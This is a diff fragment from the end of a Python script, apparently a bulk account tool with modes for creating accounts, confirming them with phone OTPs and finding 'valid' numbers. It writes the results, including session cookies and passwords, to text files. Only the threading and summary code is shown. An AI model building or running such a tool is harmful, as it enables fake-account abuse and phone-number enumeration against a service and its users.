+        numbered = list(enumerate(pairs, 1))  # (serial, (number, otp))
+        cf       = f"NS Tool_Confirmed_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+        state["confirm_file"] = cf
+        open(cf,"w").close()
+        log_info(f"📁 Saving confirmed accounts → {cf}")
+        log_info(f"  Format: serial|number|cookie|password")
+        tc       = state["threads_confirm"]
+        for chunk in split_list(numbered, tc):
+            if chunk:
+                t = threading.Thread(target=worker_confirm, args=(chunk,), daemon=True)
+                all_threads.append(t)
+
+    for t in all_threads:
+        t.start()
+    for t in all_threads:
+        t.join()
+
+    # Final summary for create/auto
+    if state["mode"] in ("create","auto") and state.get("created_file"):
+        print(f"\n{G}  ✅ Created accounts saved → {state['created_file']}{RE}")
+        print(f"{G}  Format: number|password|name{RE}\n")
+
+    # Final summary for find_valid
+    if state["mode"] == "find_valid" and state["valid_numbers"]:
+        print(f"\n{G}  ✅ Valid accounts in: {state['ns_tool_file']}{RE}")
+        print(f"{G}  Total valid: {len(state['valid_numbers'])}{RE}\n")
+
+    # Final summary for confirm
+    if state["mode"] == "confirm" and state["confirmed_accs"]:
+        print(f"\n{G}  ✅ Confirmed accounts in: {state['confirm_file']}{RE}")
+        print(f"{G}  Total confirmed: {len(state['confirmed_accs'])}{RE}\n")
+
+    show_results()
+
+# ─────────────────────────────────────────
+#  ENTRY
+# ─────────────────────────────────────────
+if __name__ == "__main__":
+    try:
+        run()
+    except KeyboardInterrupt:
+        print(f"\n{R}  Stopped by user.{RE}")
+        show_results()
